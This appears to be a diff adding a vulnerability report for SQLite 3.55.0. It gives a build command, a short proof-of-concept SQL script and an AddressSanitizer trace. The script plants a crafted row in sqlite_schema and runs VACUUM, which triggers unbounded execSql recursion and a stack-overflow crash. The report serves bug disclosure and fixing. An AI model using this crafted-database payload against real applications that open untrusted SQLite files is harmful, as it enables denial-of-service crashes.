@@ -1,0 +1,79 @@
+# Summary
+
+Running `VACUUM` on a database whose `sqlite_schema` holds a row with the text
+`INSERT INTO t SELECT s FROM r RETURNING x` makes `execSql()` recurse on its
+own returned row until the stack is exhausted. AddressSanitizer reports
+stack-overflow in `__interceptor_strlen` and the shell aborts with exit
+code 134.
+
+# Environment
+- SQLite 3.55.0
+- SQLITE_SOURCE_ID: 2026-12-03 21:45:30 11052f14bb7032e359c1d874322142a8e8214d0d0bc01fe00e2f9099ecc67beb
+- Ubuntu 20.04.3 LTS, x86_64, gcc 10.5.0, AddressSanitizer
+- Target: `./sqlite_asan` (built below)
+
+# Build
+
+```sh
+gcc -O1 -g -fsanitize=address -fno-omit-frame-pointer -DNDEBUG \
+  -DSQLITE_ENABLE_CARRAY -DSQLITE_ENABLE_DBPAGE_VTAB -DSQLITE_ENABLE_DBSTAT_VTAB \
+  -DSQLITE_ENABLE_FTS3 -DSQLITE_ENABLE_FTS4 -DSQLITE_ENABLE_FTS5 -DSQLITE_ENABLE_GEOPOLY \
+  -DSQLITE_ENABLE_MATH_FUNCTIONS -DSQLITE_ENABLE_MEMSYS5 -DSQLITE_ENABLE_PERCENTILE \
+  -DSQLITE_ENABLE_PREUPDATE_HOOK -DSQLITE_ENABLE_RTREE -DSQLITE_ENABLE_SESSION \
+  -DSQLITE_HAVE_ZLIB=1 -DSQLITE_THREADSAFE=1 -DSQLITE_DQS=0 -DSQLITE_ENABLE_BYTECODE_VTAB \
+  -DSQLITE_ENABLE_EXPLAIN_COMMENTS -DSQLITE_ENABLE_OFFSET_SQL_FUNC -DSQLITE_ENABLE_STMTVTAB \
+  -DSQLITE_ENABLE_UNKNOWN_SQL_FUNCTION -DSQLITE_STRICT_SUBTYPE=1 \
+  -I. -Isrc shell.c sqlite3.c -o sqlite_asan -ldl -lpthread -lm -lz
+```
+
+# PoC
+
+Save as `poc.sql`:
+
+```sql
+.dbconfig defensive off
+CREATE TABLE t(x);
+CREATE TABLE r(s);
+INSERT INTO r VALUES('INSERT INTO t SELECT s FROM r RETURNING x');
+PRAGMA writable_schema=ON;
+INSERT INTO sqlite_schema(type,name,tbl_name,rootpage,sql)
+  VALUES('table','evil','evil',1,(SELECT s FROM r));
+VACUUM;
+```
+
+Run:
+
+```sh
+rm -f poc.db
+timeout 600 bash -c "ulimit -s 1024; exec env ASAN_OPTIONS=detect_leaks=0:abort_on_error=1:halt_on_error=1:symbolize=1 ./sqlite_asan -batch poc.db '.read poc.sql'"
+```
+
+Exit code is 134.
+
+# Stack
+
+```text
+==255337==ERROR: AddressSanitizer: stack-overflow on address 0x7ffef477df98 (pc 0x7f3aafa62a26 bp 0x7ffef477e800 sp 0x7ffef477dfa0 T0)
+    #0 0x7f3aafa62a26 in __interceptor_strlen ../../../../src/libsanitizer/sanitizer_common/sanitizer_common_interceptors.inc:387
+    #1 0x564567360586 in sqlite3_str_vappendf sqlite3.c:33869
+    #2 0x5645673627b3 in sqlite3VMPrintf sqlite3.c:34465
+    #3 0x564567398182 in vdbeVComment sqlite3.c:90563
+    #4 0x5645673982da in sqlite3VdbeComment sqlite3.c:90570
+    #5 0x5645673b2a95 in sqlite3OpenTable sqlite3.c:142146
+    #6 0x5645674ace1e in sqlite3WhereBegin sqlite3.c:180799
+    #7 0x56456748283d in sqlite3Select sqlite3.c:161206
+    #8 0x564567506381 in sqlite3Insert sqlite3.c:143273
+    #9 0x564567512d33 in yy_reduce sqlite3.c:189150
+    #10 0x564567512d33 in sqlite3Parser sqlite3.c:190261
+    #11 0x564567512d33 in sqlite3RunParser sqlite3.c:191603
+    #12 0x5645675209aa in sqlite3Prepare sqlite3.c:152136
+    #13 0x5645675215fd in sqlite3LockAndPrepare sqlite3.c:152211
+    #14 0x564567521d1a in sqlite3_prepare_v2 sqlite3.c:152300
+    #15 0x564567545d18 in execSql sqlite3.c:165545
+    #16 0x564567545d73 in execSql sqlite3.c:165558
+    #17 0x564567545d73 in execSql sqlite3.c:165558
+    ...
+    #250 0x564567545d73 in execSql sqlite3.c:165558
+
+SUMMARY: AddressSanitizer: stack-overflow ../../../../src/libsanitizer/sanitizer_common/sanitizer_common_interceptors.inc:387 in __interceptor_strlen
+```
